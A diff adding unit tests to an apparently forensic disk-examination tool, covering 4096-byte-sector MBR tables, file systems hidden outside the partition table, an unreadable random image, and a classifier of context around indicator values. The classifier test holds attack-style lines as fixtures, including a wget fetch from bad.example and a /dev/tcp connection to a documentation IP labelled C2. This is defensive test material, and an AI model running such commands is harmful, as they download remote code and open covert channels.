@@ -52,6 +52,19 @@ class TableTests(H.TempCase):
         p = self.image("mbr", 32 << 20, "label: dos\nstart=2048, size=2048, type=83\nstart=8192, size=40960, type=5\nstart=10240, size=2048\nstart=16384, size=4096\n")
         self.assertEqual(self.read(p), ("MBR", [("sda1", 1 << 20, 1 << 20), ("sda5", 5 << 20, 1 << 20), ("sda6", 8 << 20, 2 << 20)]))
 
+    @unittest.skipUnless(fakefw.able(), "needs a loop device")
+    def test_mbr_that_counts_in_4096_byte_sectors(self):
+        p = self.image("mbr4k", 32 << 20, "label: dos\nstart=1024, size=1024, type=83\nstart=3072, size=512, type=83\n", 4096)
+        want = [("sda1", 4 << 20, 4 << 20), ("sda2", 12 << 20, 2 << 20)]
+        with open(p, "r+b") as fh:
+            self.assertEqual([(x.name, x.start, x.size) for x in D.read_table(fh, "sda", 32 << 20, 4096)[1]], want)      # recorded
+            fh.seek(4 << 20)
+            fh.write(b"XFSB")
+        self.assertEqual(self.read(p), ("MBR", want))           # not recorded: judged by what is in the partitions
+        with open(os.path.join(self.tmp, "sda.dc3dd.log"), "w") as fh:
+            fh.write("device size: 1 sectors (probed)\nsector size: 4096 bytes (probed)\n")
+        self.assertEqual((D.sector_size(self.tmp, "sda"), D.sector_size(self.tmp, "sdb"), D.sector_size("", "sda")), (4096, 0, 0))
+
     def test_no_table_and_an_endless_chain(self):
         self.assertEqual(self.read(self.image("none", 1 << 20)), ("none", [("sda", 0, 1 << 20)]))
         p = self.image("loop")
@@ -163,6 +176,12 @@ class DiskRuns(H.TempCase):
             for j in [pool.submit(fakefw.disk, trees[tree].root, p(n + ".img"), p("w_" + n), layout, dele, scheme, sector)
                       for n, (tree, layout, dele, scheme, sector) in images.items()]:
                 j.result()
+        fakefw.hidden_disk(trees["clean"].root, p("hidden.img"), p("w_hidden"))
+        fakefw.stick_folder(p("s_hidden"), p("hidden.img"), hw, compress=True)
+        with open(p("s_hidden/sda.dc3dd.log"), "w") as fh:
+            fh.write("sector size: 4096 bytes (probed)\n")
+        with open(p("dark.img"), "wb") as fh:
+            fh.write(random.Random(3).getrandbits(8 << 23).to_bytes(8 << 20, "little"))
         fakefw.stick_folder(p("s_clean"), p("clean.img"), hw)
         fakefw.stick_folder(p("s_bad"), p("bad.img"), hw, compress=True)
         fakefw.stick_folder(p("s_changed"), p("clean.img"), hw, status="incomplete")
@@ -198,6 +217,8 @@ class DiskRuns(H.TempCase):
             "bad": ["--usb", p("s_bad"), "--ioc", p("mine.txt")],
             "initrd": ["--image", p("initrd.img")],
             "noroot": ["--image", p("noroot.img")],
+            "hidden": ["--usb", p("s_hidden")],
+            "dark": ["--image", p("dark.img")],
             "big": ["--image", p("big.img"), "--no-carve"],
             "nested": ["--image", p("nested.img")],
             "changed": ["--usb", p("s_changed")],
@@ -284,6 +305,42 @@ class DiskRuns(H.TempCase):
         self.assertIn("/nested4_file1", self.places("nested").values())
         self.assertTrue([f for f in res["findings"] if any("192.0.2.9" in e.get("text", "") for e in f["evidence"]) or "/nested4_file1/scripts" in f["subject"] + f["title"]],
                         [f["title"] for f in res["findings"]])
+
+    def test_file_systems_outside_the_partition_table(self):
+        res = self.result("hidden")
+        self.assertEqual({k: v for k, v in self.places("hidden").items() if k != "sda2"}, {
+            "sda1": "/boot", "sda_unlisted1": "/", "sda_unlisted2": "/content", "sda_unlisted3": "/sda_unlisted3", "sda_unlisted4": "/var",
+            "sda_unlisted2_file1": "/sda_unlisted2_file1"})
+        rows = {r.split("\t")[1]: r for r in self.read("hidden", "disk/partitions.tsv").splitlines()}
+        self.assertIn("last used as /var, last written 2024-03-09 16:00 UTC; not in the partition table", rows["sda_unlisted3"])
+        listing = self.read("hidden", "collected/files/list.txt")
+        for path in ("/sda_unlisted3/log/old_only.log", "/sda_unlisted2_file1/inside.txt", "/content/feeds/atp.csv", "/scripts/part01.sh"):
+            self.assertIn(path, listing)
+        self.assertIn("file /image.img of sda_unlisted2", self.read("hidden", "disk/signatures.tsv"))
+        # every hit is named, and a block list or a check is not taken for the attack
+        hits = [r.split("\t") for r in self.read("hidden", "disk/raw_hits.tsv").splitlines()[1:]]
+        self.assertEqual({h[3] for h in hits}, {"file /content/hotfix/check.sh", "file /content/feeds/atp.csv", "file /var/db/atp.db"})
+        self.assertEqual({f["severity"] for f in res["findings"] if f["rule"] == "RAW-IOC"}, {"INFO"})
+        self.assertEqual([f["title"] for f in res["findings"] if f["severity"] in ("CRITICAL", "HIGH", "MEDIUM")], [])
+        area = self.read("hidden", "disk/unread_areas.tsv").splitlines()[1:]
+        self.assertTrue([a for a in area if "random-looking" in a and int(a.split("\t")[2]) >= 19 << 20], area)
+        self.assertIn("look encrypted", " ".join(c["detail"] for c in res["coverage"] if c["status"] == "missing"))
+
+    def test_disk_of_which_nothing_can_be_read(self):
+        res = self.result("dark")
+        self.assertTrue(res["verdict"].startswith("NOT EXAMINED"), res["verdict"])
+        self.assertEqual(self.read("dark", "collected/logs/listing.txt").strip(), "")       # not the workstation's own folders
+
+    def test_text_around_a_value(self):
+        from xfa.checks import raw_context
+        names = {"2own", ".pg.sh", ".post_mi", "/tmp/.a.pgsql"}
+        for want, text, value in (
+                ("used", "wget -q http://bad.example/p.sh -O /tmp/p", "bad.example"), ("used", "x=1; /bin/rm -f /tmp/2own /tmp/.pg.sh /g/.post_MI", ".post_mi"),
+                ("used", "exec 3<>/dev/tcp/192.0.2.7/443", "192.0.2.7"), ("used", "id >/tmp/.a.PGSQL", "/tmp/.a.pgsql"), ("used", "/tmp/.a.PGSQL && sh /tmp/x", "/tmp/.a.pgsql"),
+                ("listed", 'n=$(netstat -na | grep -c "192.0.2.6:\\|192.0.2.7:")', "192.0.2.7"), ("listed", 'l="/tmp/x.sh /tmp/2own /tmp/.pg.sh /g/.post_MI"', ".post_mi"),
+                ("listed", "192.0.2.7,,C2/Generic-A,1587661738", "192.0.2.7"), ("listed", "add atp 192.0.2.7", "192.0.2.7"),
+                ("alone", "bad.example", "bad.example"), ("alone", "/tmp/x.sh /tmp/2own", "2own")):
+            self.assertEqual(raw_context(text, value, names), want, text)
 
     def test_disk_without_readable_system_files(self):
         res = self.result("noroot")
